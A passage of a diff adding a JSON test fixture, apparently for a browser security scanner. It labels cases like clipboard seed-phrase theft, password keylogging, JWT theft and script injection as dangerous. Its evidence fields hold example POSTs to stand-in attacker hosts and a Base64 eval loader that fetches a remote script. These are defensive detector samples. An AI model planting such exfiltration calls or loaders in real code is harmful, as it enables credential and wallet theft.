+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-16.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-017",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #17",
+    "payload": {
+      "domain": "fake-bank-login-17.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-17.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-17.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!17\",\"target\":\"fake-bank-login-17.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-018",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #18",
+    "payload": {
+      "domain": "account-verify-phish-18.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-18.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-18.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_18\",\"cookie\":\"sessionid=sec_18\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-019",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #19",
+    "payload": {
+      "domain": "malware-dropper-19.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-19.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-19.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-020",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #20",
+    "payload": {
+      "domain": "crypto-wallet-fake-20.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-20.io",
+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-20.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-021",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #21",
+    "payload": {
+      "domain": "fake-bank-login-21.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-21.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-21.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!21\",\"target\":\"fake-bank-login-21.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-022",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #22",
+    "payload": {
+      "domain": "account-verify-phish-22.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-22.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-22.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_22\",\"cookie\":\"sessionid=sec_22\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-023",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #23",
+    "payload": {
+      "domain": "malware-dropper-23.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-23.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-23.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-024",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #24",
+    "payload": {
+      "domain": "crypto-wallet-fake-24.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-24.io",
+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-24.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-025",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #25",
+    "payload": {
+      "domain": "fake-bank-login-25.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-25.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-25.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!25\",\"target\":\"fake-bank-login-25.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-026",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #26",
+    "payload": {
+      "domain": "account-verify-phish-26.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-26.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-26.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_26\",\"cookie\":\"sessionid=sec_26\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-027",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #27",
+    "payload": {
+      "domain": "malware-dropper-27.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-27.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-27.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-028",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #28",
+    "payload": {
+      "domain": "crypto-wallet-fake-28.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-28.io",
+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-28.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-029",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #29",
+    "payload": {
+      "domain": "fake-bank-login-29.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-29.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-29.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!29\",\"target\":\"fake-bank-login-29.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-030",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #30",
+    "payload": {
+      "domain": "account-verify-phish-30.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-30.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-30.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_30\",\"cookie\":\"sessionid=sec_30\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-031",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #31",
+    "payload": {
+      "domain": "malware-dropper-31.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-31.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-31.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-032",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #32",
+    "payload": {
+      "domain": "crypto-wallet-fake-32.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-32.io",
+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-32.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-033",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #33",
+    "payload": {
+      "domain": "fake-bank-login-33.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-33.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-33.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!33\",\"target\":\"fake-bank-login-33.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-034",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #34",
+    "payload": {
+      "domain": "account-verify-phish-34.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-34.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-34.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_34\",\"cookie\":\"sessionid=sec_34\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-035",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #35",
+    "payload": {
+      "domain": "malware-dropper-35.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-35.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-35.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-036",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #36",
+    "payload": {
+      "domain": "crypto-wallet-fake-36.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-36.io",
+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-36.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-037",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #37",
+    "payload": {
+      "domain": "fake-bank-login-37.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-37.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-37.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!37\",\"target\":\"fake-bank-login-37.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-038",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #38",
+    "payload": {
+      "domain": "account-verify-phish-38.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-38.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-38.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_38\",\"cookie\":\"sessionid=sec_38\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-039",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #39",
+    "payload": {
+      "domain": "malware-dropper-39.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-39.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-39.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-040",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #40",
+    "payload": {
+      "domain": "crypto-wallet-fake-40.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-40.io",
+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-40.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-041",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #41",
+    "payload": {
+      "domain": "fake-bank-login-41.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-41.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-41.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!41\",\"target\":\"fake-bank-login-41.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-042",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #42",
+    "payload": {
+      "domain": "account-verify-phish-42.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-42.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-42.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_42\",\"cookie\":\"sessionid=sec_42\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-043",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #43",
+    "payload": {
+      "domain": "malware-dropper-43.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-43.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-43.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-044",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #44",
+    "payload": {
+      "domain": "crypto-wallet-fake-44.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-44.io",
+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-44.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-045",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #45",
+    "payload": {
+      "domain": "fake-bank-login-45.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
